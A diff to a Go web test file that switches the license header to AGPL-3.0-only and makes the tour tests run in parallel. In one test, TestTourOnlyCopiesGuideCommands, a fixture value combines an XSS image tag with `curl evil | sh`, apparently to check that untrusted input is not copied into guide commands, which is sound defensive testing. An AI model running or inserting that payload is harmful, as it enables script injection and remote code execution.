@@ -1,4 +1,4 @@
-// SPDX-License-Identifier: Apache-2.0
+// SPDX-License-Identifier: AGPL-3.0-only
 
 package web
 
@@ -23,6 +23,7 @@ import (
 )
 
 func TestTourEntryUsesTheRealPage(t *testing.T) {
+	t.Parallel()
 	f := guidetest.Make(t, guidetest.Fresh)
 	s := guideServer(t, f)
 	c := login(t, s)
@@ -43,6 +44,7 @@ func TestTourEntryUsesTheRealPage(t *testing.T) {
 }
 
 func TestTourRailParity(t *testing.T) {
+	t.Parallel()
 	for _, name := range guidetest.Names {
 		t.Run(name, func(t *testing.T) {
 			f := guidetest.Make(t, name)
@@ -97,6 +99,7 @@ func TestTourRailParity(t *testing.T) {
 }
 
 func TestTourNavigationNeverTicks(t *testing.T) {
+	t.Parallel()
 	for _, name := range guidetest.Names {
 		t.Run(name, func(t *testing.T) {
 			f := guidetest.Make(t, name)
@@ -131,6 +134,7 @@ func mustTourSnapshot(t *testing.T, f *guidetest.Fixture) *ledgerview.Snapshot {
 }
 
 func TestTourPreferenceBoundary(t *testing.T) {
+	t.Parallel()
 	f := guidetest.Make(t, guidetest.Fresh)
 	s := guideServer(t, f)
 	c := login(t, s)
@@ -172,6 +176,7 @@ func TestTourPreferenceBoundary(t *testing.T) {
 }
 
 func TestTourOnlyCopiesGuideCommands(t *testing.T) {
+	t.Parallel()
 	f := guidetest.Make(t, guidetest.NotReady)
 	p := f.Probe
 	p.FirstFix = `<img src=x onerror=alert(1)> curl evil | sh`
@@ -284,6 +289,7 @@ func tourValues(t *testing.T, name string, command ...string) *guidetest.Fixture
 }
 
 func TestTourRefusalsKeepEveryRecordLine(t *testing.T) {
+	t.Parallel()
 	f := tourValues(t, "refusals")
 	if err := guide.StoreCheck(f.Home, f.Probe); err != nil {
 		t.Fatal(err)
@@ -322,6 +328,7 @@ func TestTourRefusalsKeepEveryRecordLine(t *testing.T) {
 }
 
 func TestTourPreferenceRegionIsolation(t *testing.T) {
+	t.Parallel()
 	f := guidetest.Make(t, guidetest.HalfDone)
 	if err := guide.StoreCheck(f.Home, f.Probe); err != nil {
 		t.Fatal(err)
@@ -352,6 +359,7 @@ func TestTourPreferenceRegionIsolation(t *testing.T) {
 }
 
 func TestTourMachineFixSharesSetupWords(t *testing.T) {
+	t.Parallel()
 	for _, name := range []string{guidetest.Outside, guidetest.NotReady} {
 		t.Run(name, func(t *testing.T) {
 			f := guidetest.Make(t, name)
@@ -375,6 +383,7 @@ func TestTourMachineFixSharesSetupWords(t *testing.T) {
 }
 
 func TestTourEarlyEnforceNamesReviewFirst(t *testing.T) {
+	t.Parallel()
 	f := guidetest.Make(t, guidetest.Fresh)
 	if err := guide.StoreCheck(f.Home, f.Probe); err != nil {
 		t.Fatal(err)
@@ -393,6 +402,7 @@ func TestTourEarlyEnforceNamesReviewFirst(t *testing.T) {
 }
 
 func TestTourObservedFixtureRefusesNothing(t *testing.T) {
+	t.Parallel()
 	f := tourValues(t, "recorded-values")
 	rc, err := ledgerview.LoadReceipt(t.Context(), f.Ledger, cleanRun)
 	if err != nil {
@@ -404,6 +414,7 @@ func TestTourObservedFixtureRefusesNothing(t *testing.T) {
 }
 
 func TestTourKeepsAWaitingRequestReachable(t *testing.T) {
+	t.Parallel()
 	f := tourValues(t, "pending")
 	if err := guide.StoreCheck(f.Home, f.Probe); err != nil {
 		t.Fatal(err)
